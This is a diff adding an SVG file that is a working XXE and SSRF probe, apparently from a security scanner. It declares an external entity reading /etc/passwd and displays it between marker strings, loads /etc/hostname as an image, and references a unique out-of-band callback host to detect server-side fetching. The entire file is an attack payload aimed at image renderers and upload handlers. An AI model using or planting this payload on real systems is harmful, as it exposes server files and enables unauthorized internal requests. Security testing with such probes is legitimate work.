@@ -1,0 +1,9 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="760" height="340">
+<rect width="760" height="340" fill="#ffffff"/>
+<text x="4" y="16" font-family="monospace" font-size="12" fill="#000">SVGOK-bbe7209</text>
+<text x="4" y="34" font-family="monospace" font-size="8" fill="#000">XXE-START &xxe; XXE-END</text>
+<image xlink:href="file:///etc/hostname" x="4" y="50" width="700" height="90"/>
+<image xlink:href="https://0qmb3qoon3tbm3904x34chzpzyhl1t3oj.oob.whatisthisington.com/svg-nested" x="4" y="150" width="60" height="60"/>
+</svg>
